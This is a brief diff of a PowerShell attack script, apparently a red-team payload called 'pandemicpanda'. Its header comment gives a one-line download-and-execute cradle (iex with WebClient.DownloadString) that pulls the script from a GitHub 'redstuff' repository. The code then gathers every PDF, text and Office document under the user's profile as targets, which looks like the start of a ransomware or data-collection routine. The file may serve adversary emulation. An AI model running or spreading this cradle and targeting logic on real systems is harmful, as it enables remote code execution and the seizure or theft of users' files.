@@ -1,4 +1,4 @@
-## to be executed as; powershell -nop -c "iex(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/kaywoz/bluestuff/main/powershell/payload-pandemicpanda-7z.ps1')"
+## to be executed as; powershell -nop -c "iex(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/kaywoz/redstuff/main/powershell/payload-pandemicpanda-7z.ps1')"
 
 # gather all targets 
 $targets = gci -Path c:\users\$env:USERNAME  -Recurse -Include *.pdf,*.txt,*.doc*,*.ppt*,*.xls*
